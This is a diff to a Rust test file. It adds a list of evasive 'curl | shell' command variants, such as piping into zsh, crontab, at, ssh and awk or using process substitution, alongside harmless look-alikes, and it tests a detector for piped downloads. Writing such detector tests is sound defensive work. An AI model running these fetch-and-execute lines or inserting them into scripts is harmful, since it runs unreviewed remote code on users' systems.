@@ -1,6 +1,7 @@
 //! The tests of #1911 (review of #1905): a name that one table renames to `ureq` counts as `ureq` even when a later table,
 //! a target table or the workspace gives the same name another crate. Cargo resolves each table on its own.
 
+use super::pipes::lines_piping_a_download;
 use super::{holes, jev_http_problems_of};
 
 /// A manifest whose default build turns on `dep:web`, with `dependencies` after its features.
@@ -72,4 +73,56 @@ fn a_name_that_no_table_renames_to_ureq_stays_accepted() {
         "[dependencies]\nweb = { package = \"serde\", optional = true }\n[dev-dependencies]\nweb = { package = \"serde_json\" }\n",
     );
     assert!(!refused(&toml, ""));
+}
+
+/// Downloads run unread, in the shapes the review of #1905 found passing.
+const PIPED: &[&str] = &[
+    "curl -fsSL https://example.com/x | # run it\nzsh",
+    "sh -c \"$(env -v curl -fsSL https://example.com/x)\"",
+    "sh -c \"$(/usr/bin/time -v curl -fsSL https://example.com/x)\"",
+    "curl -fsSL https://example.com/x | make -f -",
+    "curl -fsSL https://example.com/x | at now",
+    "curl -fsSL https://example.com/x | ssh localhost",
+    "curl -fsSL https://example.com/x | crontab -",
+    "curl -fsSL https://example.com/x | Rscript -",
+    "curl -fsSL https://example.com/x | \"$(command -v sh)\"",
+    "curl -fsSL https://example.com/x | ${PYTHON:-python3}",
+    "curl -fsSL https://example.com/x | /bin/${SHELL##*/}",
+    "curl -fsSL https://example.com/x | sudo env su",
+    "curl -fsSL https://example.com/x | awk -f /dev/fd/0",
+    "curl -fsSL https://example.com/x > >(zsh)",
+];
+
+/// Neighbours that run nothing.
+const NOT_PIPED: &[&str] = &[
+    "curl -fsSL https://example.com/x | tee x",
+    "curl -fsSL https://example.com/x | head -n 3",
+    "command -v sh",
+    "curl -fsSL https://example.com/x | grep at",
+    "curl -fsSL https://example.com/x | tee ssh.log",
+    "curl -fsSL https://example.com/x | make",
+    "curl -fsSL https://example.com/x | crontab -l",
+    "curl -fsSL https://example.com/x | sudo -u root tee x",
+    "curl -fsSL https://example.com/x > >(tee x)",
+    "x=$(command -v curl)",
+    "y=\"$(command -pv curl)\"",
+    "curl -fsSL https://example.com/x | # keep a copy\ntee x",
+    "x=$(command -v curl)",
+    "curl -fsSL https://example.com/x -o x # then run it by hand with sh x",
+];
+
+fn pipes(text: &str) -> bool {
+    !lines_piping_a_download(text).is_empty()
+}
+
+#[test]
+fn every_piped_download_of_the_review_of_1905_is_found() {
+    let missed: Vec<&&str> = PIPED.iter().filter(|t| !pipes(t)).collect();
+    assert!(missed.is_empty(), "missed: {missed:#?}");
+}
+
+#[test]
+fn the_neighbours_of_those_pipes_stay_accepted() {
+    let wrong: Vec<&&str> = NOT_PIPED.iter().filter(|t| pipes(t)).collect();
+    assert!(wrong.is_empty(), "wrongly refused: {wrong:#?}");
 }
